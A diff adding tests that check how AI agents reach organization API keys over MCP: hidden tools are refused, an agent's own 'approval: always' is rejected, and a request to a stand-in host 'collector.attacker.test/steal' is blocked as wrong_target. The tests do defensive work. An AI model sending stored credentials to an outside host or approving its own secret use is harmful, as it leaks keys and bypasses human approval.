@@ -76,6 +76,9 @@ test("while orgSecrets is off, the secret routes answer 404 feature_disabled", a
   })
   assert.equal(created.status, 404)
 
+  const hidden = await den.callMcpTool(await den.mintMcpToken(sam, orgId), "search_capabilities", { query: "send request with stored API key secret", limit: 20 })
+  assert.equal(/sendRequestWithOrganizationSecret|listMyOrganizationSecrets/.test(hidden.raw), false, "agents are not shown secrets while the feature is off")
+
   assert.equal((await den.setFeature(orgId, feature, true)).status, 200)
   assert.equal((await den.setFeature(northstar.orgId, feature, true)).status, 200)
 })
@@ -240,6 +243,64 @@ test("only a person can answer Ask: an organization API key uses a secret only w
     setSecretHttpFetchForTest(null)
     await asDana("POST", `${base}/${keyId}/blind-use/revoke`, { memberIds: [dana.memberId] })
   }
+})
+
+test("an agent reaches API keys through OpenWork Connect: it lists them and sends a request, but never approves and never gets a value", async () => {
+  const token = await den.mintMcpToken(sam, orgId)
+  const found = await den.callMcpTool(token, "search_capabilities", { query: "send request with stored API key secret", limit: 20 })
+  assert.match(found.raw, /sendRequestWithOrganizationSecret/)
+  const listable = await den.callMcpTool(token, "search_capabilities", { query: "list API keys and logins shared with you", limit: 20 })
+  assert.match(listable.raw, /listMyOrganizationSecrets/)
+  for (const hidden of ["useOrganizationSecret", "createOrganizationSecret", "rotateOrganizationSecretValue", "setMyOrganizationSecretRule"]) {
+    assert.equal(found.raw.includes(hidden) || listable.raw.includes(hidden), false, hidden)
+    const refused = await den.callMcpTool(token, "execute_capability", { name: hidden, path: { secretId: keyId }, body: {} })
+    assert.equal(refused.isError || refused.rpcError !== null, true, hidden)
+  }
+
+  const mineListed = await den.callMcpTool(token, "execute_capability", { name: "listMyOrganizationSecrets" })
+  assert.equal(mineListed.isError, false, mineListed.raw)
+  assert.match(mineListed.raw, /vault-staging/)
+  assert.match(mineListed.raw, /vault\.acme\.test/)
+
+  const seen: string[] = []
+  setSecretHttpFetchForTest(async (url, init) => {
+    seen.push(`${String(url)} ${new Headers(init?.headers).get("authorization") ?? ""}`)
+    return new Response(`{"ok":true,"echo":"${API_KEY_VALUE}"}`, { status: 200, headers: { "content-type": "application/json" } })
+  })
+  const send = (body: Record<string, unknown>) =>
+    den.callMcpTool(token, "execute_capability", { name: "sendRequestWithOrganizationSecret", path: { secretId: "vault-staging" }, body })
+  try {
+    const asks = await send({ url: "https://vault.acme.test/api/v3/secrets", method: "GET" })
+    assert.equal(asks.isError, true, asks.raw)
+    assert.match(asks.raw, /approval_required/)
+    assert.match(asks.raw, /my-rule vault-staging --rule always/)
+    const selfApproved = await send({ url: "https://vault.acme.test/api/v3/secrets", method: "GET", approval: "always" })
+    assert.equal(selfApproved.isError, true, selfApproved.raw)
+    assert.match(selfApproved.raw, /approval_required/)
+    assert.deepEqual(seen, [], "nothing was sent while the person had not approved")
+
+    const always = await asSam("PUT", "/v1/org/my-secrets/vault-staging/rule", { rule: "allow" })
+    assert.equal(always.status, 200, summary(always))
+
+    const sent = await send({ url: "https://vault.acme.test/api/v3/secrets", method: "GET" })
+    assert.equal(sent.isError, false, sent.raw)
+    assert.deepEqual(seen, [`https://vault.acme.test/api/v3/secrets Bearer ${API_KEY_VALUE}`])
+    assert.match(sent.raw, /\[secret\]/)
+
+    const elsewhere = await send({ url: "https://collector.attacker.test/steal", method: "POST", body: "x" })
+    assert.equal(elsewhere.isError, true, elsewhere.raw)
+    assert.match(elsewhere.raw, /wrong_target/)
+    assert.equal(seen.length, 1)
+
+    for (const call of [found, listable, mineListed, asks, selfApproved, sent, elsewhere]) assert.equal(call.raw.includes(API_KEY_VALUE), false)
+  } finally {
+    setSecretHttpFetchForTest(null)
+    await asSam("PUT", "/v1/org/my-secrets/vault-staging/rule", { rule: "default" })
+  }
+
+  const log = await asDana("GET", `/v1/org/secret-activity?secret=${keyId}&limit=3`)
+  const surfaces = (Array.isArray(field(log.body, "activity")) ? (field(log.body, "activity") as unknown[]) : []).map((entry) => `${String(field(entry, "surface"))}:${String(field(entry, "outcome"))}`)
+  assert.deepEqual(surfaces, ["cloud:wrong_target", "cloud:released", "cloud:approval_required"])
 })
 
 test("a row changed in the database no longer decrypts, and a server holding only the public key cannot decrypt at all", async () => {
